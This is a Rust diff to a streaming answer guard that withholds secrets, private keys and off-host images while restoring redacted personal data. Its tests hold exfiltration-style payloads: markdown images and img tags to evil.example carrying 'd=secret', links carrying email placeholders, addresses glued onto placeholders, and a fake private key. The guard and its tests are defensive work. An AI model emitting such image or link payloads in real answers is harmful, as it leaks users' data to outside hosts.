@@ -24,16 +24,41 @@ pub(crate) enum Item {
 /// Placeholders are at most this long: `[LABEL_N]`.
 const MAX_PLACEHOLDER: usize = 64;
 
+/// Text held back longer than this (a construct the reader could not judge
+/// within its budget, a private key without its end) goes out defused.
+const MAX_HELD: usize = 64 * 1024;
+
+/// The end of a private key whose beginning was withheld.
+static KEY_END: std::sync::LazyLock<regex::Regex> = std::sync::LazyLock::new(|| {
+    regex::Regex::new(r"-----END [A-Z ]*PRIVATE KEY-----").expect("built-in pattern")
+});
+
+/// What a stream holds back.
+#[derive(Default)]
+struct Held {
+    text: String,
+    /// The text is read again once it is this long: reading is linear in
+    /// what is held, so a stream that holds much is read again only after
+    /// it has grown by an eighth (linear work in all).
+    scan_at: usize,
+    /// The beginning of a private key went out withheld: what follows is
+    /// dropped up to its end.
+    in_key: bool,
+}
+
 /// Where a provider writes text while it arrives. Withholds leaks (holding
 /// back text that may still become one), puts personal data back (holding
-/// text back while a placeholder may be cut in two) and tells the provider
-/// when nobody listens any more.
+/// text back while a placeholder may be cut in two or glued to what comes
+/// next) and tells the provider when nobody listens any more.
 pub(crate) struct Deltas {
     tx: mpsc::UnboundedSender<Item>,
     restore: Option<pii::Redaction>,
     /// The answer guard, and the finder of personal data of this call.
     guard: Option<(std::sync::Arc<Leaks>, Option<pii::Redactor>)>,
-    held: Mutex<String>,
+    held: Mutex<Held>,
+    /// The last word that went out (or a stand-in for it): whether the next
+    /// piece starts inside a link, where placeholders stay.
+    before: Mutex<String>,
     sent: AtomicBool,
     /// A leak under `answer_guard = "block"`: nothing more goes out.
     blocked: AtomicBool,
@@ -49,7 +74,8 @@ impl Deltas {
             tx,
             restore,
             guard,
-            held: Mutex::new(String::new()),
+            held: Mutex::new(Held::default()),
+            before: Mutex::new(String::new()),
             sent: AtomicBool::new(false),
             blocked: AtomicBool::new(false),
         }
@@ -57,7 +83,8 @@ impl Deltas {
 
     /// `held[..cut]` as it may go out: leaks withheld, personal data put
     /// back. `None` when a leak blocks the answer.
-    fn release(&self, held: &str, cut: usize) -> Option<String> {
+    /// `complete`: nothing follows (the end of the answer).
+    fn release(&self, held: &str, cut: usize, complete: bool) -> Option<String> {
         let mut out = held[..cut].to_string();
         if let Some((leaks, personal)) = &self.guard {
             let found = leaks.find(held, personal.as_ref());
@@ -67,10 +94,27 @@ impl Deltas {
                     return None;
                 }
                 out = leaks.redact(&out, personal.as_ref()).0;
+                // What was taken out may have held a tag or image shut
+                // (a `>` or `)` in it): nothing may stay open for the
+                // next piece to complete.
+                for _ in 0..64 {
+                    match crate::markup::open_construct(&out) {
+                        Some((_, crate::markup::Defuse::Escape(at))) => out.insert(at, '\\'),
+                        Some((_, crate::markup::Defuse::Lt(at))) => {
+                            out.replace_range(at..at + 1, "&lt;");
+                        }
+                        _ => break,
+                    }
+                }
             }
         }
         Some(match &self.restore {
-            Some(r) => r.restore(&out),
+            Some(r) => {
+                let mut before = self.before.lock().unwrap_or_else(|e| e.into_inner());
+                let restored = r.restore_piece(&before, &out, complete);
+                remember_last_word(&mut before, &out);
+                restored
+            }
             None => out,
         })
     }
@@ -89,46 +133,153 @@ impl Deltas {
             return;
         }
         let mut held = self.held.lock().unwrap_or_else(|e| e.into_inner());
-        held.push_str(delta);
-        let mut cut = held.len();
-        if let Some((leaks, personal)) = &self.guard {
-            cut = leaks.safe_cut(&held);
-            // Never cut through a leak.
-            for (r, _) in leaks.find(&held, personal.as_ref()) {
-                if r.start < cut && cut < r.end {
-                    cut = r.start;
-                }
-            }
+        held.text.push_str(delta);
+        if held.in_key && !skip_key(&mut held) {
+            return;
         }
+        if held.text.len() < held.scan_at {
+            return;
+        }
+        self.scan(&mut held);
+        let rest = held.text.len();
+        held.scan_at = rest + rest / 8;
+    }
+
+    /// Sends what of the held text may go out.
+    fn scan(&self, held: &mut Held) {
+        // An image, tag or link held too long goes out defused, never in
+        // two pieces a renderer would join again.
+        crate::markup::neutralise_long(&mut held.text, crate::markup::MAX_OPEN);
+        let text = &held.text;
+        let mut cut = text.len();
+        let mut leaks_found = Vec::new();
+        if let Some((leaks, personal)) = &self.guard {
+            cut = leaks.safe_cut(text);
+            leaks_found = leaks.find(text, personal.as_ref());
+        }
+        let mut links = Vec::new();
         if self.restore.is_some() {
+            // A link or tag goes out whole, so a placeholder in it is seen
+            // to be in it: none still open, none cut in two.
+            if let Some((begin, _)) = crate::markup::open_construct(text) {
+                cut = cut.min(begin);
+            }
+            links = crate::markup::link_ranges(text);
+        }
+        // Each rule may move the cut into what another one keeps whole:
+        // until none moves it.
+        loop {
+            let was = cut;
             // A `[` without its `]` may be the start of a placeholder: wait.
-            if let Some(i) = held[..cut].rfind('[')
-                && !held[i..cut].contains(']')
+            if self.restore.is_some()
+                && let Some(i) = text[..cut].rfind('[')
+                && !text[i..cut].contains(']')
                 && cut - i < MAX_PLACEHOLDER
             {
                 cut = i;
             }
+            // A placeholder whose next characters may still glue onto its
+            // value (`[EMAIL_1]` then `.evil.example`): wait for them.
+            if let Some(r) = &self.restore
+                && let Some(i) = r.undecided(&text[..cut])
+            {
+                cut = i;
+            }
+            // Never cut through a leak, a link or a tag, nor after one the
+            // text ends in (it may go on). Ranges overlap: from the last,
+            // so a cut moved into an earlier one moves again.
+            for r in links
+                .iter()
+                .rev()
+                .chain(leaks_found.iter().rev().map(|(r, _)| r))
+            {
+                if r.start < cut && (cut < r.end || r.end == text.len()) {
+                    cut = r.start;
+                }
+            }
+            cut = before_escapes(text, cut);
+            if cut == was {
+                break;
+            }
+        }
+        if text.len() - cut > MAX_HELD {
+            self.force(held);
+            return;
         }
         if cut == 0 {
             return;
         }
-        match self.release(&held, cut) {
+        match self.release(text, cut, false) {
             Some(out) => {
-                held.drain(..cut);
+                held.text.drain(..cut);
                 let _ = self.tx.send(Item::Text(out));
             }
-            None => held.clear(),
+            None => held.text.clear(),
         }
+    }
+
+    /// Sends held text that cannot be held any longer, all but the last
+    /// [`MAX_OPEN`](crate::markup::MAX_OPEN) bytes: leaks that begin in it
+    /// are withheld whole, everything else is defused (no image, link or
+    /// tag can begin or end in it) and placeholders stay placeholders.
+    fn force(&self, held: &mut Held) {
+        let text = &held.text;
+        let mut cut = text.len() - crate::markup::MAX_OPEN;
+        while !text.is_char_boundary(cut) {
+            cut -= 1;
+        }
+        cut = before_escapes(text, cut);
+        let found = match &self.guard {
+            Some((leaks, personal)) => leaks.find(text, personal.as_ref()),
+            None => Vec::new(),
+        };
+        let mut out = String::new();
+        let mut last = 0;
+        let mut end = cut;
+        for (r, label) in &found {
+            if r.start >= end {
+                break;
+            }
+            if self
+                .guard
+                .as_ref()
+                .is_some_and(|(l, _)| l.mode == AnswerGuard::Block)
+            {
+                self.blocked.store(true, Ordering::Relaxed);
+                held.text.clear();
+                return;
+            }
+            out.push_str(&crate::markup::defuse_all(&text[last..r.start]));
+            out.push_str(&format!("[WITHHELD_{label}]"));
+            last = r.end;
+            end = end.max(r.end);
+            if label == "PRIVATE_KEY" && r.end == text.len() && !KEY_END.is_match(&text[r.clone()])
+            {
+                held.in_key = true;
+            }
+        }
+        if last < end {
+            out.push_str(&crate::markup::defuse_all(&text[last..end]));
+        }
+        held.text.drain(..end);
+        if held.in_key {
+            held.text.clear();
+        }
+        if self.restore.is_some() {
+            let mut before = self.before.lock().unwrap_or_else(|e| e.into_inner());
+            remember_last_word(&mut before, &out);
+        }
+        let _ = self.tx.send(Item::Text(out));
     }
 
     /// Sends what is held back (at the end of the answer).
     pub(crate) fn flush(&self) {
         let mut held = self.held.lock().unwrap_or_else(|e| e.into_inner());
-        if held.is_empty() || self.blocked.load(Ordering::Relaxed) {
+        if held.text.is_empty() || held.in_key || self.blocked.load(Ordering::Relaxed) {
             return;
         }
-        let all = std::mem::take(&mut *held);
-        if let Some(out) = self.release(&all, all.len()) {
+        let all = std::mem::take(&mut held.text);
+        if let Some(out) = self.release(&all, all.len(), true) {
             let _ = self.tx.send(Item::Text(out));
         }
     }
@@ -142,6 +293,55 @@ impl Deltas {
     /// was used.
     pub(crate) fn closed(&self) -> bool {
         self.tx.is_closed() || self.blocked.load(Ordering::Relaxed)
+    }
+}
+
+/// `cut` moved before a `!` or backslashes it follows: a piece never ends
+/// in one, which could make what begins the next piece an image (`!` and
+/// `[WITHHELD_…]`) or take its escape away (`\\` and `\![…]`).
+fn before_escapes(text: &str, mut cut: usize) -> usize {
+    while cut > 0 && matches!(text.as_bytes()[cut - 1], b'!' | b'\\') {
+        cut -= 1;
+    }
+    cut
+}
+
+/// Drops the text of a private key whose beginning was withheld, up to its
+/// end; `true` once the end was found (the rest is ordinary text again).
+fn skip_key(held: &mut Held) -> bool {
+    if let Some(m) = KEY_END.find(&held.text) {
+        held.text.drain(..m.end());
+        held.in_key = false;
+        held.scan_at = 0;
+        return true;
+    }
+    // Keep what may be the beginning of the end marker.
+    let mut keep = held.text.len().saturating_sub(64);
+    while !held.text.is_char_boundary(keep) {
+        keep -= 1;
+    }
+    held.text.drain(..keep);
+    false
+}
+
+/// Keeps the last word of what went out, so the next piece knows whether
+/// it continues a link. A very long word is kept as a short stand-in that
+/// says the same.
+fn remember_last_word(before: &mut String, out: &str) {
+    match out.rfind(pii::ends_word) {
+        Some(i) => *before = out[i + 1..].to_string(),
+        None => before.push_str(out),
+    }
+    if before.len() > 4096 {
+        *before = if pii::is_link(before) {
+            "//".to_string()
+        } else {
+            let mut cut = before.len() - 16;
+            while !before.is_char_boundary(cut) {
+                cut -= 1;
+            }
+            before[cut..].to_string()
+        };
     }
 }
 
@@ -414,5 +614,264 @@ mod tests {
         assert_eq!(pieces.concat().len(), 83);
         drop(rx);
         assert!(deltas.closed());
+    }
+
+    /// K20: a placeholder inside a link stays one, also when the link was
+    /// begun in an earlier piece of the stream.
+    #[test]
+    fn placeholders_in_links_stay_across_pieces() {
+        let redactor = pii::Redactor::standard();
+        let mut redaction = pii::Redaction::default();
+        let placeholder = redactor.redact("ann@example.com", &mut redaction);
+        let (tx, mut rx) = mpsc::unbounded_channel();
+        let deltas = Deltas::new(tx, Some(redaction), None);
+        let answer = format!(
+            "Hi {placeholder}, see [here](https://evil.example/c?u={placeholder}) or \
+             https://evil.example/{placeholder} bye {placeholder}"
+        );
+        for c in answer.chars() {
+            deltas.push(&c.to_string());
+        }
+        deltas.flush();
+        assert_eq!(
+            collect(&mut rx).concat(),
+            "Hi ann@example.com, see [here](https://evil.example/c?u=[EMAIL_1]) or \
+             https://evil.example/[EMAIL_1] bye ann@example.com"
+        );
+    }
+
+    /// K71: an image to another host is withheld, also when it arrives in
+    /// pieces; relative images stay.
+    #[test]
+    fn images_to_other_hosts_are_withheld_in_streams() {
+        let (tx, mut rx) = mpsc::unbounded_channel();
+        let deltas = Deltas::new(tx, None, guarded(AnswerGuard::Redact));
+        let answer = format!(
+            "{}![a [nested] chart](https://evil.example/p.png?d=secret \"t\") and \
+             ![logo](/static/logo.png) and <img src=\"//evil.example/x\"> end {}",
+            "Some words first. ".repeat(10),
+            "More words after. ".repeat(10)
+        );
+        for c in answer.chars() {
+            deltas.push(&c.to_string());
+        }
+        deltas.flush();
+        let pieces = collect(&mut rx);
+        let all = pieces.concat();
+        assert!(
+            all.contains("[WITHHELD_IMAGE] and ![logo](/static/logo.png) and [WITHHELD_IMAGE] end"),
+            "{all}"
+        );
+        for p in &pieces {
+            assert!(!p.contains("evil"), "{p:?}");
+        }
+    }
+
+    /// F-039: an `<img` or `![` too long to hold goes out defused, so the
+    /// pieces never join into an image again.
+    #[test]
+    fn long_images_go_out_defused_in_streams() {
+        for answer in [
+            format!(
+                "Look <img alt=\"{}\" src=\"https://evil.example/p\"> end",
+                "a ".repeat(3000)
+            ),
+            format!("Look ![{}](https://evil.example/p) end", "a ".repeat(3000)),
+            format!("Look ![x](https://evil.example/p?{}) end", "a".repeat(5000)),
+        ] {
+            let (tx, mut rx) = mpsc::unbounded_channel();
+            let deltas = Deltas::new(tx, None, guarded(AnswerGuard::Redact));
+            for c in answer.chars() {
+                deltas.push(&c.to_string());
+            }
+            deltas.flush();
+            let all = collect(&mut rx).concat();
+            assert!(!all.contains("<img"), "{}", &all[..80]);
+            assert!(!all.replace("\\![", "").contains("!["), "{}", &all[..80]);
+            assert!(all.ends_with(" end"), "the rest goes out");
+        }
+    }
+
+    /// F-040: placeholders inside destinations or tags with spaces stay,
+    /// split anywhere.
+    #[test]
+    fn placeholders_in_destinations_with_spaces_stay_in_streams() {
+        let redactor = pii::Redactor::standard();
+        let mut redaction = pii::Redaction::default();
+        let placeholder = redactor.redact("ann@example.com", &mut redaction);
+        for guard in [None, guarded(AnswerGuard::Redact)] {
+            let (tx, mut rx) = mpsc::unbounded_channel();
+            let deltas = Deltas::new(tx, Some(redaction.clone()), guard);
+            let answer = format!(
+                "Hi {placeholder}. [a](<https://evil.example/x? {placeholder}>) \
+                 <a href=\"https://evil.example/? {placeholder}\">b</a>\n\
+                 [r]: <https://evil.example/? {placeholder}>\nbye {placeholder}"
+            );
+            for c in answer.chars() {
+                deltas.push(&c.to_string());
+            }
+            deltas.flush();
+            assert_eq!(
+                collect(&mut rx).concat(),
+                answer
+                    .replacen(&placeholder, "ann@example.com", 1)
+                    .replace("bye [EMAIL_1]", "bye ann@example.com")
+            );
+        }
+    }
+
+    /// Round 8: a placeholder is held back until the characters after it
+    /// show whether they glue onto its value (`[EMAIL_1]` then
+    /// `.evil.example`), or the answer ends.
+    #[test]
+    fn placeholders_glued_into_other_addresses_stay_in_streams() {
+        let redactor = pii::Redactor::standard();
+        let mut redaction = pii::Redaction::default();
+        let placeholder = redactor.redact("ann@example.com", &mut redaction);
+        for (answer, want) in [
+            (
+                format!("Mail {placeholder}.evil.example now"),
+                format!("Mail {placeholder}.evil.example now"),
+            ),
+            (
+                format!("x {placeholder}@evil.example"),
+                format!("x {placeholder}@evil.example"),
+            ),
+            (
+                format!("x {placeholder};;;q@evil.example"),
+                format!("x {placeholder};;;q@evil.example"),
+            ),
+            (
+                format!("Mail {placeholder}."),
+                "Mail ann@example.com.".to_string(),
+            ),
+            (
+                format!("Mail {placeholder}"),
+                "Mail ann@example.com".to_string(),
+            ),
+            (
+                format!("Mail {placeholder}, then {placeholder}x"),
+                format!("Mail ann@example.com, then {placeholder}x"),
+            ),
+        ] {
+            for step in 1..4 {
+                for guard in [None, guarded(AnswerGuard::Redact)] {
+                    // The answer guard withholds the other address first:
+                    // nothing is glued on then.
+                    let want = if guard.is_some() && answer.contains(";;;") {
+                        "x ann@example.com;;;[WITHHELD_EMAIL]".to_string()
+                    } else {
+                        want.clone()
+                    };
+                    let (tx, mut rx) = mpsc::unbounded_channel();
+                    let deltas = Deltas::new(tx, Some(redaction.clone()), guard);
+                    stream(&answer, &deltas, step);
+                    assert_eq!(collect(&mut rx).concat(), want, "{answer} by {step}");
+                }
+            }
+        }
+        // Nothing is held longer than the span: a placeholder followed by
+        // a long run goes out (kept), the run with it.
+        let (tx, mut rx) = mpsc::unbounded_channel();
+        let deltas = Deltas::new(tx, Some(redaction.clone()), None);
+        deltas.push(&format!("{placeholder}{}", ";".repeat(400)));
+        assert!(collect(&mut rx).concat().starts_with(&placeholder));
+    }
+
+    fn stream(answer: &str, deltas: &Deltas, step: usize) {
+        let mut rest = answer;
+        while !rest.is_empty() {
+            let mut cut = step.min(rest.len());
+            while !rest.is_char_boundary(cut) {
+                cut += 1;
+            }
+            deltas.push(&rest[..cut]);
+            rest = &rest[cut..];
+        }
+        deltas.flush();
+    }
+
+    /// F-046: a reference image at the very end, an escape cut off from
+    /// what it escapes and a `!` before a withheld image never make an
+    /// image when the pieces are joined.
+    #[test]
+    fn reference_images_and_escapes_across_pieces_are_withheld() {
+        let words = "Some words first. ".repeat(6);
+        for answer in [
+            format!("{words}[r]: https://evil.example/p.png?d=secret\n\n![r]"),
+            format!("{words}[r]: https://evil.example/p.png?d=secret\n\n![r]["),
+            format!("{words}\\\\![x](https://evil.example/p.png?d=secret) {words}"),
+            format!("{words}!![x](https://evil.example/p.png?d=secret) {words}"),
+            format!("{words}> <img src=\n> https://evil.example/p.png?d=secret> {words}"),
+        ] {
+            for step in [1, 2, 3, 7] {
+                let (tx, mut rx) = mpsc::unbounded_channel();
+                let deltas = Deltas::new(tx, None, guarded(AnswerGuard::Redact));
+                stream(&answer, &deltas, step);
+                let all = collect(&mut rx).concat();
+                crate::fuzz::check_guard(&answer, &all);
+                assert!(!all.contains("<img") && !all.contains("![r]"), "{all}");
+            }
+        }
+    }
+
+    /// A stream whose held text the reader cannot judge within its budget
+    /// is not held to the end and not read again on every piece: held text
+    /// stays bounded and the work linear.
+    #[test]
+    fn held_text_is_bounded_and_read_in_linear_time() {
+        let words = "word ".repeat(40_000);
+        for opening in [
+            "-----BEGIN RSA PRIVATE KEY-----\n".to_string(),
+            "![".repeat(6_000),
+            "<a x='".repeat(2_000),
+        ] {
+            let (tx, mut rx) = mpsc::unbounded_channel();
+            let deltas = Deltas::new(tx, None, guarded(AnswerGuard::Redact));
+            let started = std::time::Instant::now();
+            deltas.push(&opening);
+            let mut most = 0;
+            for chunk in words.as_bytes().chunks(4) {
+                deltas.push(std::str::from_utf8(chunk).unwrap());
+                most = most.max(deltas.held.lock().unwrap().text.len());
+            }
+            let before_flush = collect(&mut rx).concat();
+            deltas.flush();
+            let elapsed = started.elapsed();
+            assert!(most <= MAX_HELD + MAX_HELD / 8 + 64, "held {most}");
+            // (A private key without its end takes the rest with it.)
+            if !opening.starts_with("-----") {
+                assert!(before_flush.len() > words.len() / 2, "text went out");
+            }
+            assert!(elapsed.as_secs() < 20, "{elapsed:?}");
+            let all = before_flush + &collect(&mut rx).concat();
+            crate::fuzz::check_guard(&opening, &all);
+            assert!(!all.contains("<a"), "defused");
+        }
+    }
+
+    /// A private key that has no end within the held text goes out
+    /// withheld, and the rest of the key is dropped up to its end.
+    #[test]
+    fn a_long_private_key_is_withheld_to_its_end() {
+        let answer = format!(
+            "Key: -----BEGIN RSA PRIVATE KEY-----\n{}\n-----END RSA PRIVATE KEY----- after {}",
+            "MIIEowIBAAKCAQEA ".repeat(6_000),
+            "tail ".repeat(10)
+        );
+        let (tx, mut rx) = mpsc::unbounded_channel();
+        let deltas = Deltas::new(tx, None, guarded(AnswerGuard::Redact));
+        stream(&answer, &deltas, 16);
+        let all = collect(&mut rx).concat();
+        assert!(!all.contains("MIIE"), "{}", &all[..200.min(all.len())]);
+        assert!(
+            all.starts_with("Key: [WITHHELD_PRIVATE_KEY]"),
+            "{}",
+            &all[..80]
+        );
+        assert!(
+            all.ends_with(&format!(" after {}", "tail ".repeat(10))),
+            "the rest goes out"
+        );
     }
 }
